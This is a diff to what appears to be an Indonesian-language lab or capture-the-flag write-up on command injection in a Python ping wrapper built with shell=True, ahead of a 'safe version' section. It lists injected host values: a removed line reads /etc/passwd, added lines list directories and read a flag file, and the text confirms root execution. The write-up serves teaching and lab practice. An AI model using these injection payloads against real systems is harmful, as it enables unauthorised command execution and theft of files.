@@ -19,11 +19,12 @@ out = subprocess.run("ping -c 2 %s" % host, shell=True, capture_output=True, tex
 ```
 host = 127.0.0.1; id
 host = $(whoami)
-host = 127.0.0.1 && cat /etc/passwd
+host = ;pwd;ls ../..        # cari dulu posisi berkas flag
+host = ;cat ../../flag_discovery/flag_cmd.txt    # (di container: cwd=/app; sesuaikan jika jalan dari repo root: tanpa ../..)
 ```
 
 Terverifikasi: output `uid=0(root)` muncul di halaman hasil (container lab berjalan
-sebagai root di dalamnya).
+sebagai root di dalamnya), dan berkas flag terbaca.
 
 ## Versi Aman
 
